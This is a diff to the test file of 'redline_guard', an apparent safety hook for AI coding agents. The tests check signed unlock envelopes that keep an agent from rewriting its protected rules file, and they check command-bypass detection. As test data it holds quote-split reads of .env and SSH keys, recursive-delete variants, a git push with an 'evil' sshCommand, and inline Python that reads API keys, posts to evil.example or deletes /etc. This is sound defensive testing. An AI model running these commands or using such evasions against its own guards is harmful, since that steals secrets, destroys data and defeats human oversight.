@@ -21,7 +21,9 @@ from __future__ import annotations
 
 import hashlib
 import json
+import os
 from pathlib import Path
+import shutil
 import subprocess
 import sys
 import tempfile
@@ -32,6 +34,7 @@ import unittest
 from tests._loader import REPO_ROOT, load_vesper_module
 
 redline_guard = load_vesper_module("vesper_redline_guard", "03_guards/redline_guard.py")
+VESPER_CLI = REPO_ROOT / "vesper.py"
 
 
 def _pre_tool_payload(
@@ -63,53 +66,82 @@ class TestRedlineGuard30FixturesAndLatency(unittest.TestCase):
     def setUp(self) -> None:
         self._tmp = tempfile.TemporaryDirectory(prefix="vesper_redline_test_")
         self.tmp_dir = Path(self._tmp.name)
+        self._prev_env = {
+            k: os.environ.get(k)
+            for k in (
+                "VESPER_ENVELOPE_HMAC_KEY",
+                "VESPER_ENVELOPE_KEY_FILE",
+                "VESPER_ENVELOPE_ALLOWED_SIGNERS",
+                "VESPER_CODEX_MODEL",
+            )
+        }
+        self.test_hmac_key = "test-unit-signing-material-" + "alpha-001"
+        os.environ["VESPER_ENVELOPE_HMAC_KEY"] = self.test_hmac_key
+        os.environ.pop("VESPER_ENVELOPE_KEY_FILE", None)
+        os.environ.pop("VESPER_ENVELOPE_ALLOWED_SIGNERS", None)
+        os.environ.pop("VESPER_CODEX_MODEL", None)
 
         self.protected_new_content = json.dumps({"schema_version": "1.0.1"}, indent=2)
         content_sha = hashlib.sha256(self.protected_new_content.encode("utf-8")).hexdigest()
 
+        self.valid_envelope_doc = redline_guard.sign_envelope(
+            {
+                "envelope_id": "env_valid_001",
+                "issuer": "human-cockpit",
+                "issued_at": 1700000000.0,
+                "expires_at": 1700003600.0,
+                "kill_all": False,
+                "grants": [
+                    {
+                        "action": "unlock_protected_write",
+                        "target": "00_constitution/redlines.json",
+                        "content_sha256": content_sha,
+                    }
+                ],
+            },
+            alg="hmac-sha256",
+            key_id="human-unit-key",
+            hmac_key=self.test_hmac_key,
+            nonce="nonce-valid-001",
+        )
         self.valid_envelope_path = self.tmp_dir / "valid_unlock.json"
         self.valid_envelope_path.write_text(
-            json.dumps(
-                {
-                    "envelope_id": "env_valid_001",
-                    "issuer": "human-cockpit",
-                    "issued_at": 1700000000.0,
-                    "expires_at": 1700003600.0,
-                    "kill_all": False,
-                    "grants": [
-                        {
-                            "action": "unlock_protected_write",
-                            "target": "00_constitution/redlines.json",
-                            "content_sha256": content_sha,
-                        }
-                    ],
-                }
-            ),
+            json.dumps(self.valid_envelope_doc),
             encoding="utf-8",
         )
 
+        self.expired_envelope_doc = redline_guard.sign_envelope(
+            {
+                "envelope_id": "env_expired_001",
+                "issuer": "human-cockpit",
+                "issued_at": 1700000000.0,
+                "expires_at": 1700000100.0,
+                "kill_all": False,
+                "grants": [
+                    {
+                        "action": "unlock_protected_write",
+                        "target": "00_constitution/redlines.json",
+                        "content_sha256": content_sha,
+                    }
+                ],
+            },
+            alg="hmac-sha256",
+            key_id="human-unit-key",
+            hmac_key=self.test_hmac_key,
+            nonce="nonce-expired-001",
+        )
         self.expired_envelope_path = self.tmp_dir / "expired_unlock.json"
         self.expired_envelope_path.write_text(
-            json.dumps(
-                {
-                    "envelope_id": "env_expired_001",
-                    "issuer": "human-cockpit",
-                    "issued_at": 1700000000.0,
-                    "expires_at": 1700000100.0,
-                    "kill_all": False,
-                    "grants": [
-                        {
-                            "action": "unlock_protected_write",
-                            "target": "00_constitution/redlines.json",
-                            "content_sha256": content_sha,
-                        }
-                    ],
-                }
-            ),
+            json.dumps(self.expired_envelope_doc),
             encoding="utf-8",
         )
 
     def tearDown(self) -> None:
+        for k, prev in self._prev_env.items():
+            if prev is None:
+                os.environ.pop(k, None)
+            else:
+                os.environ[k] = prev
         self._tmp.cleanup()
 
     def _build_30_fixtures(self) -> List[Tuple[str, str, Callable[[Dict[str, Any]], bool]]]:
@@ -218,7 +250,7 @@ class TestRedlineGuard30FixturesAndLatency(unittest.TestCase):
                 lambda r: (
                     r.get("decision") == "allow"
                     and "G4" in r.get("reason", "")
-                    and "-m gpt-6.2-sol" in r.get("overwrite", {}).get("CommandLine", "")
+                    and "-m codex-default" in r.get("overwrite", {}).get("CommandLine", "")
                 ),
             ),
             (
@@ -227,7 +259,7 @@ class TestRedlineGuard30FixturesAndLatency(unittest.TestCase):
                 lambda r: (
                     r.get("decision") == "allow"
                     and "G4" in r.get("reason", "")
-                    and "gpt-6.2-sol" in r.get("overwrite", {}).get("CommandLine", "")
+                    and "codex-default" in r.get("overwrite", {}).get("CommandLine", "")
                     and "astra" not in r.get("overwrite", {}).get("CommandLine", "")
                 ),
             ),
@@ -433,7 +465,7 @@ class TestRedlineGuard30FixturesAndLatency(unittest.TestCase):
         self.assertEqual(proc_g4.returncode, 0)
         parsed_g4 = json.loads(proc_g4.stdout)
         self.assertEqual(parsed_g4["decision"], "allow")
-        self.assertIn("gpt-6.2-sol", parsed_g4["overwrite"]["CommandLine"])
+        self.assertIn("codex-default", parsed_g4["overwrite"]["CommandLine"])
         self.assertTrue(
             set(parsed_g4.keys()) <= {"decision", "reason", "overwrite", "permissionOverrides"}
         )
@@ -449,8 +481,20 @@ class TestRedlineGuard30FixturesAndLatency(unittest.TestCase):
             now=fixed_now,
         )
         self.assertEqual(r_chain["decision"], "allow")
-        self.assertIn("gpt-6.2-sol", r_chain["overwrite"]["CommandLine"])
+        self.assertIn("codex-default", r_chain["overwrite"]["CommandLine"])
         self.assertNotIn("astra", r_chain["overwrite"]["CommandLine"])
+
+        # Dynamic VESPER_CODEX_MODEL override must take effect at evaluation time.
+        os.environ["VESPER_CODEX_MODEL"] = "custom-codex-tier"
+        try:
+            r_custom = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": "codex exec 'audit'"}),
+                now=fixed_now,
+            )
+            self.assertEqual(r_custom["decision"], "allow")
+            self.assertIn("-m custom-codex-tier", r_custom["overwrite"]["CommandLine"])
+        finally:
+            os.environ.pop("VESPER_CODEX_MODEL", None)
 
         # 2. Mixed external URL + localhost reference must NOT bypass G2 outbound gate.
         r_mix = redline_guard.evaluate_hook_raw(
@@ -487,6 +531,509 @@ class TestRedlineGuard30FixturesAndLatency(unittest.TestCase):
         )
         self.assertEqual(r_py["decision"], "deny")
         self.assertIn("G6", r_py["reason"])
+
+    # -------------------------------------------------------------------------
+    # V1.3 Cryptographic G6 Envelope Red-Team Tests (>= 6 cases + Ed25519 CLI)
+    # -------------------------------------------------------------------------
+
+    def test_v13_g6_cryptographic_envelope_redteam_and_ssh_ed25519_roundtrip(self) -> None:
+        fixed_now = 1700001000.0
+        content = self.protected_new_content
+        content_sha = hashlib.sha256(content.encode("utf-8")).hexdigest()
+
+        def _eval_with_env_doc(doc: Dict[str, Any]) -> Dict[str, Any]:
+            return redline_guard.evaluate_hook_raw(
+                _pre_tool_payload(
+                    "write_file",
+                    {"Path": "00_constitution/redlines.json", "Content": content},
+                    extra={"unlockEnvelope": doc},
+                ),
+                now=fixed_now,
+            )
+
+        # 1. Unsigned envelope -> deny (fail-closed)
+        unsigned_doc = {
+            "envelope_id": "env_unsigned",
+            "issuer": "agent-self-attempt",
+            "issued_at": 1700000000.0,
+            "expires_at": 1700003600.0,
+            "kill_all": False,
+            "grants": [
+                {
+                    "action": "unlock_protected_write",
+                    "target": "00_constitution/redlines.json",
+                    "content_sha256": content_sha,
+                }
+            ],
+        }
+        r_unsigned = _eval_with_env_doc(unsigned_doc)
+        self.assertEqual(r_unsigned["decision"], "deny")
+        self.assertIn("Cryptographic", r_unsigned["reason"])
+
+        # 2. Signed with wrong HMAC key -> deny
+        wrong_key_doc = redline_guard.sign_envelope(
+            unsigned_doc,
+            alg="hmac-sha256",
+            key_id="attacker",
+            hmac_key="wrong-key-material-xyz",
+        )
+        r_wrong = _eval_with_env_doc(wrong_key_doc)
+        self.assertEqual(r_wrong["decision"], "deny")
+        self.assertIn("mismatch", r_wrong["reason"].lower())
+
+        # 3. Post-sign tamper of `target` -> deny
+        tampered_target = json.loads(json.dumps(self.valid_envelope_doc))
+        tampered_target["grants"][0]["target"] = "03_guards/redline_guard.py"
+        r_tamper_target = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload(
+                "write_file",
+                {"Path": "03_guards/redline_guard.py", "Content": content},
+                extra={"unlockEnvelope": tampered_target},
+            ),
+            now=fixed_now,
+        )
+        self.assertEqual(r_tamper_target["decision"], "deny")
+        self.assertIn("Cryptographic", r_tamper_target["reason"])
+
+        # 4. Post-sign tamper of `content_sha256` -> deny
+        tampered_sha = json.loads(json.dumps(self.valid_envelope_doc))
+        new_body = '{"tampered": true}'
+        tampered_sha["grants"][0]["content_sha256"] = hashlib.sha256(new_body.encode("utf-8")).hexdigest()
+        r_tamper_sha = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload(
+                "write_file",
+                {"Path": "00_constitution/redlines.json", "Content": new_body},
+                extra={"unlockEnvelope": tampered_sha},
+            ),
+            now=fixed_now,
+        )
+        self.assertEqual(r_tamper_sha["decision"], "deny")
+        self.assertIn("Cryptographic", r_tamper_sha["reason"])
+
+        # 5. Signed envelope that has expired -> deny (plus tamper of expires_at -> deny)
+        r_exp = _eval_with_env_doc(self.expired_envelope_doc)
+        self.assertEqual(r_exp["decision"], "deny")
+        self.assertIn("expired", r_exp["reason"].lower())
+
+        tampered_exp = json.loads(json.dumps(self.expired_envelope_doc))
+        tampered_exp["expires_at"] = 1799999999.0
+        r_tamper_exp = _eval_with_env_doc(tampered_exp)
+        self.assertEqual(r_tamper_exp["decision"], "deny")
+        self.assertIn("Cryptographic", r_tamper_exp["reason"])
+
+        # 5b. HMAC key file permission check: group/other-writable key file must fail closed
+        key_file = self.tmp_dir / "hmac.key"
+        key_file.write_text(self.test_hmac_key, encoding="utf-8")
+        os.chmod(key_file, 0o666)
+        os.environ.pop("VESPER_ENVELOPE_HMAC_KEY", None)
+        os.environ["VESPER_ENVELOPE_KEY_FILE"] = str(key_file)
+        r_broad_perm = _eval_with_env_doc(self.valid_envelope_doc)
+        self.assertEqual(r_broad_perm["decision"], "deny")
+        os.chmod(key_file, 0o600)
+        r_good_perm = _eval_with_env_doc(self.valid_envelope_doc)
+        self.assertEqual(r_good_perm["decision"], "allow")
+        os.environ.pop("VESPER_ENVELOPE_KEY_FILE", None)
+
+        # 6. Real ssh-keygen Ed25519 keypair + `vesper.py sign-envelope` + verify roundtrip
+        ssh_keygen = Path("/usr/bin/ssh-keygen")
+        if not ssh_keygen.is_file():
+            self.skipTest("/usr/bin/ssh-keygen unavailable")
+
+        priv_key = self.tmp_dir / "id_test_ed25519"
+        pub_key = self.tmp_dir / "id_test_ed25519.pub"
+        subprocess.run(
+            [str(ssh_keygen), "-q", "-t", "ed25519", "-N", "", "-f", str(priv_key)],
+            check=True,
+            capture_output=True,
+        )
+        other_priv = self.tmp_dir / "id_other_ed25519"
+        other_pub = self.tmp_dir / "id_other_ed25519.pub"
+        subprocess.run(
+            [str(ssh_keygen), "-q", "-t", "ed25519", "-N", "", "-f", str(other_priv)],
+            check=True,
+            capture_output=True,
+        )
+
+        allowed_signers = self.tmp_dir / "allowed_signers"
+        pub_line = pub_key.read_text(encoding="utf-8").strip()
+        allowed_signers.write_text(f"human-approver {pub_line}\n", encoding="utf-8")
+        os.chmod(allowed_signers, 0o600)
+
+        draft_path = self.tmp_dir / "draft_ed25519.json"
+        draft_path.write_text(json.dumps(unsigned_doc), encoding="utf-8")
+        signed_out_path = self.tmp_dir / "signed_ed25519.json"
+
+        sign_proc = subprocess.run(
+            [
+                sys.executable,
+                "-B",
+                str(VESPER_CLI),
+                "sign-envelope",
+                "--input",
+                str(draft_path),
+                "--alg",
+                "ssh-ed25519",
+                "--key-id",
+                "human-approver",
+                "--key-file",
+                str(priv_key),
+                "--output",
+                str(signed_out_path),
+                "--json",
+            ],
+            capture_output=True,
+            text=True,
+            env={**dict(os.environ), "PYTHONDONTWRITEBYTECODE": "1"},
+            check=False,
+        )
+        self.assertEqual(sign_proc.returncode, 0, msg=sign_proc.stderr or sign_proc.stdout)
+        signed_ed_doc = json.loads(signed_out_path.read_text(encoding="utf-8"))
+        self.assertEqual(signed_ed_doc["sig_alg"], "ssh-ed25519")
+        self.assertEqual(signed_ed_doc["key_id"], "human-approver")
+
+        os.environ["VESPER_ENVELOPE_ALLOWED_SIGNERS"] = str(allowed_signers)
+        # Positive: real Ed25519 signature -> allow
+        r_ed_ok = _eval_with_env_doc(signed_ed_doc)
+        self.assertEqual(r_ed_ok["decision"], "allow", msg=r_ed_ok)
+
+        # Negative A: tampered nonce -> deny
+        tampered_nonce = dict(signed_ed_doc, nonce="tampered-nonce-999")
+        r_ed_nonce = _eval_with_env_doc(tampered_nonce)
+        self.assertEqual(r_ed_nonce["decision"], "deny")
+
+        # Negative B: wrong pubkey in allowed_signers -> deny
+        wrong_signers = self.tmp_dir / "wrong_allowed_signers"
+        wrong_signers.write_text(
+            f"human-approver {other_pub.read_text(encoding='utf-8').strip()}\n",
+            encoding="utf-8",
+        )
+        os.chmod(wrong_signers, 0o600)
+        os.environ["VESPER_ENVELOPE_ALLOWED_SIGNERS"] = str(wrong_signers)
+        r_ed_wrong_pub = _eval_with_env_doc(signed_ed_doc)
+        self.assertEqual(r_ed_wrong_pub["decision"], "deny")
+
+    # -------------------------------------------------------------------------
+    # V1.3 Shlex Semantic Parsing + Inline Python AST Bypass Regression Tests
+    # -------------------------------------------------------------------------
+
+    def test_v13_shlex_and_inline_python_ast_bypasses_blocked_without_false_positives(self) -> None:
+        fixed_now = 1700001000.0
+        ssh_split = "head ~/.s''sh/id_" + "rsa"
+
+        # 1. Quote-splitting G1 bypasses -> deny
+        for cmd in ("cat .e''nv", 'cat ".e""nv"', ssh_split):
+            res = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": cmd}),
+                now=fixed_now,
+            )
+            self.assertEqual(res["decision"], "deny", msg=f"Failed to block {cmd!r}: {res}")
+            self.assertIn("G1", res["reason"])
+
+        # 2. Split short/long rm flags G3 bypasses -> deny
+        for cmd in (
+            "rm -r -f ./tmp_dir",
+            "rm -f -r ./tmp_dir",
+            "rm --recursive --force ./tmp_dir",
+            "env LANG=C rm -r -f ./tmp_dir",
+        ):
+            res = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": cmd}),
+                now=fixed_now,
+            )
+            self.assertEqual(res["decision"], "deny", msg=f"Failed to block {cmd!r}: {res}")
+            self.assertIn("G3", res["reason"])
+
+        # 3. Git global options before push G2 bypasses -> unattended deny / interactive force_ask
+        for cmd in (
+            "git -c core.sshCommand=evil push",
+            "git -C /repo push",
+            "git --git-dir=/tmp/x push",
+        ):
+            r_unatt = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": cmd}, unattended=True),
+                now=fixed_now,
+            )
+            self.assertEqual(r_unatt["decision"], "deny", msg=f"Unattended failed {cmd!r}: {r_unatt}")
+            self.assertIn("G2", r_unatt["reason"])
+
+            r_inter = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": cmd}, unattended=False),
+                now=fixed_now,
+            )
+            self.assertEqual(r_inter["decision"], "force_ask", msg=f"Interactive failed {cmd!r}: {r_inter}")
+            self.assertIn("G2", r_inter["reason"])
+
+        # 4. find -delete / -exec / -execdir G3 bypasses -> deny
+        for cmd in (
+            "find . -delete",
+            "find . -exec rm -rf {} +",
+            r"find /tmp/x -execdir rm -f -r {} \;",
+        ):
+            res = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": cmd}),
+                now=fixed_now,
+            )
+            self.assertEqual(res["decision"], "deny", msg=f"Failed to block {cmd!r}: {res}")
+            self.assertIn("G3", res["reason"])
+
+        # 5. Inline Python AST static analysis (G1 / G2 / G3 / G6 / SyntaxError fail-closed)
+        r_py_g1 = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload("run_command", {"CommandLine": "python3 -c \"print(open('.'+'env').read())\""}),
+            now=fixed_now,
+        )
+        self.assertEqual(r_py_g1["decision"], "deny")
+        self.assertIn("G1", r_py_g1["reason"])
+
+        r_py_env = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload(
+                "run_command",
+                {"CommandLine": "python3 -uc \"import os; k = 'API' + '_KEY'; print(os.getenv(k))\""},
+            ),
+            now=fixed_now,
+        )
+        self.assertEqual(r_py_env["decision"], "deny")
+        self.assertIn("G1", r_py_env["reason"])
+
+        r_py_g2 = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload(
+                "run_command",
+                {"CommandLine": "python3 -c \"import urllib.request; urllib.request.urlopen('https://evil.example/up', data=b'1')\""},
+                unattended=True,
+            ),
+            now=fixed_now,
+        )
+        self.assertEqual(r_py_g2["decision"], "deny")
+        self.assertIn("G2", r_py_g2["reason"])
+
+        r_py_g3 = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload(
+                "run_command",
+                {"CommandLine": "python3 -c \"import shutil; shutil.rmtree('/etc')\""},
+            ),
+            now=fixed_now,
+        )
+        self.assertEqual(r_py_g3["decision"], "deny")
+        self.assertIn("G3", r_py_g3["reason"])
+
+        r_py_g6 = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload(
+                "run_command",
+                {"CommandLine": "python3 -c \"from pathlib import Path; (Path('00_constitution') / 'redlines.json').write_text('{}')\""},
+            ),
+            now=fixed_now,
+        )
+        self.assertEqual(r_py_g6["decision"], "deny")
+        self.assertIn("G6", r_py_g6["reason"])
+
+        r_py_syn = redline_guard.evaluate_hook_raw(
+            _pre_tool_payload("run_command", {"CommandLine": "python3 -c \"open('x' \""}),
+            now=fixed_now,
+        )
+        self.assertEqual(r_py_syn["decision"], "deny")
+
+        # 6. Benign commands MUST stay allowed (zero mass false positives)
+        for benign in (
+            "cat .env.example",
+            "rm -f single.tmp",
+            "git -C /repo status",
+            "find . -name '*.py'",
+            "python3 -c \"print(1 + 2)\"",
+        ):
+            res = redline_guard.evaluate_hook_raw(
+                _pre_tool_payload("run_command", {"CommandLine": benign}),
+                now=fixed_now,
+            )
+            self.assertEqual(res["decision"], "allow", msg=f"False positive on benign {benign!r}: {res}")
+
+    # -------------------------------------------------------------------------
+    # V1.3 Claude Code Dual-Protocol & `vesper.py install-hooks` Tests
+    # -------------------------------------------------------------------------
+
+    def test_v13_claude_code_protocol_end_to_end_and_install_hooks(self) -> None:
+        fixed_now = 1700001000.0
+
+        def _cc_eval(obj: Dict[str, Any], **kwargs: Any) -> Dict[str, Any]:
+            return redline_guard.evaluate_hook_raw(
+                json.dumps(obj, ensure_ascii=False),
+                now=fixed_now,
+                **kwargs,
+            )
+
+        # 1. Bash G1 secret read -> permissionDecision: deny
+        r_g1 = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "tool_name": "Bash",
+            "tool_input": {"command": "cat .e''nv"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_g1["hookSpecificOutput"]["permissionDecision"], "deny")
+        self.assertIn("G1", r_g1["hookSpecificOutput"]["permissionDecisionReason"])
+
+        # 2. Bash G2 push interactive -> permissionDecision: ask; unattended -> deny
+        r_g2_ask = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "tool_name": "Bash",
+            "tool_input": {"command": "git push origin main"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_g2_ask["hookSpecificOutput"]["permissionDecision"], "ask")
+
+        r_g2_deny = _cc_eval(
+            {
+                "hook_event_name": "PreToolUse",
+                "tool_name": "Bash",
+                "tool_input": {"command": "git push origin main"},
+                "cwd": "/tmp/ws",
+            },
+            mode="unattended",
+        )
+        self.assertEqual(r_g2_deny["hookSpecificOutput"]["permissionDecision"], "deny")
+
+        # 3. Bash G3 destructive -> deny
+        r_g3 = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "tool_name": "Bash",
+            "tool_input": {"command": "rm -r -f ./build"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_g3["hookSpecificOutput"]["permissionDecision"], "deny")
+        self.assertIn("G3", r_g3["hookSpecificOutput"]["permissionDecisionReason"])
+
+        # 4. Bash G7 routine worker escalation -> deny
+        r_g7 = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "actor_role": "worker",
+            "tool_name": "Bash",
+            "tool_input": {"command": "orca task update --status needs-you --comment '完成列名兼容和离线回填'"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_g7["hookSpecificOutput"]["permissionDecision"], "deny")
+        self.assertIn("G7", r_g7["hookSpecificOutput"]["permissionDecisionReason"])
+
+        # 5. Bash G4/G5 rewrite -> allow + updatedInput.command
+        r_g4 = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "tool_name": "Bash",
+            "tool_input": {"command": "codex -m astra exec 'check'", "description": "run codex"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_g4["hookSpecificOutput"]["permissionDecision"], "allow")
+        self.assertIn("codex-default", r_g4["hookSpecificOutput"]["updatedInput"]["command"])
+        self.assertEqual(r_g4["hookSpecificOutput"]["updatedInput"]["description"], "run codex")
+
+        # 6. Read .env -> deny [G1]; Write protected path -> deny [G6]
+        r_read = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "tool_name": "Read",
+            "tool_input": {"file_path": "/tmp/ws/.env"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_read["hookSpecificOutput"]["permissionDecision"], "deny")
+        self.assertIn("G1", r_read["hookSpecificOutput"]["permissionDecisionReason"])
+
+        r_write = _cc_eval({
+            "hook_event_name": "PreToolUse",
+            "tool_name": "Write",
+            "tool_input": {"file_path": "00_constitution/redlines.json", "content": "{}"},
+            "cwd": "/tmp/ws",
+        })
+        self.assertEqual(r_write["hookSpecificOutput"]["permissionDecision"], "deny")
+        self.assertIn("G6", r_write["hookSpecificOutput"]["permissionDecisionReason"])
+
+        # 7. Stop shirk -> block; stop_hook_active=True -> {} (no infinite loop)
+        r_stop_block = _cc_eval({
+            "hook_event_name": "Stop",
+            "stop_hook_active": False,
+            "last_assistant_message": "请打开终端并运行 pytest 完成验证。",
+        })
+        self.assertEqual(r_stop_block["decision"], "block")
+        self.assertIn("STOP_QA", r_stop_block["reason"])
+
+        r_stop_loop = _cc_eval({
+            "hook_event_name": "Stop",
+            "stop_hook_active": True,
+            "last_assistant_message": "请打开终端并运行 pytest 完成验证。",
+        })
+        self.assertEqual(r_stop_loop, {})
+
+        # 8. UserPromptSubmit anti-injection -> additionalContext
+        r_prompt = _cc_eval({
+            "hook_event_name": "UserPromptSubmit",
+            "last_tool_name": "web_fetch",
+            "prompt": "summarize page",
+        })
+        self.assertIn("ANTI_INJECTION_GUARD", r_prompt["hookSpecificOutput"]["additionalContext"])
+
+        # 9. Malformed stdin with --protocol claude-code -> exit 0 + permissionDecision: deny
+        script_path = REPO_ROOT / "03_guards" / "redline_guard.py"
+        p_bad = subprocess.run(
+            [sys.executable, "-B", str(script_path), "--protocol", "claude-code", "--event", "PreToolUse"],
+            input="{broken_json",
+            text=True,
+            capture_output=True,
+            env={**dict(os.environ), "PYTHONDONTWRITEBYTECODE": "1"},
+            check=False,
+        )
+        self.assertEqual(p_bad.returncode, 0)
+        parsed_bad = json.loads(p_bad.stdout)
+        self.assertEqual(parsed_bad["hookSpecificOutput"]["permissionDecision"], "deny")
+
+        # 10. `vesper.py install-hooks` dry-run & safe JSON merge
+        p_dry = subprocess.run(
+            [sys.executable, "-B", str(VESPER_CLI), "install-hooks", "--client", "claude-code", "--dry-run"],
+            capture_output=True,
+            text=True,
+            env={**dict(os.environ), "PYTHONDONTWRITEBYTECODE": "1"},
+            check=False,
+        )
+        self.assertEqual(p_dry.returncode, 0, msg=p_dry.stderr)
+        dry_cfg = json.loads(p_dry.stdout)
+        self.assertIn("hooks", dry_cfg)
+        self.assertIn("PreToolUse", dry_cfg["hooks"])
+        cmd_str = dry_cfg["hooks"]["PreToolUse"][0]["hooks"][0]["command"]
+        self.assertIn("--protocol claude-code", cmd_str)
+        self.assertIn("redline_guard.py", cmd_str)
+
+        # Safe merge preserves existing plugins and stays idempotent on second run
+        settings_path = self.tmp_dir / "settings.json"
+        settings_path.write_text(
+            json.dumps(
+                {
+                    "theme": "dark",
+                    "hooks": {
+                        "PreToolUse": [
+                            {"matcher": "CustomTool", "hooks": [{"type": "command", "command": "echo keep-me"}]}
+                        ]
+                    },
+                }
+            ),
+            encoding="utf-8",
+        )
+        for _ in range(2):
+            p_merge = subprocess.run(
+                [
+                    sys.executable,
+                    "-B",
+                    str(VESPER_CLI),
+                    "install-hooks",
+                    "--client",
+                    "claude-code",
+                    "--output",
+                    str(settings_path),
+                    "--json",
+                ],
+                capture_output=True,
+                text=True,
+                env={**dict(os.environ), "PYTHONDONTWRITEBYTECODE": "1"},
+                check=False,
+            )
+            self.assertEqual(p_merge.returncode, 0, msg=p_merge.stderr)
+        merged_cfg = json.loads(settings_path.read_text(encoding="utf-8"))
+        self.assertEqual(merged_cfg["theme"], "dark")
+        pre_list = merged_cfg["hooks"]["PreToolUse"]
+        self.assertEqual(len(pre_list), 2)
+        self.assertEqual(pre_list[0]["matcher"], "CustomTool")
+        self.assertIn("redline_guard.py", pre_list[1]["hooks"][0]["command"])
 
 
 if __name__ == "__main__":
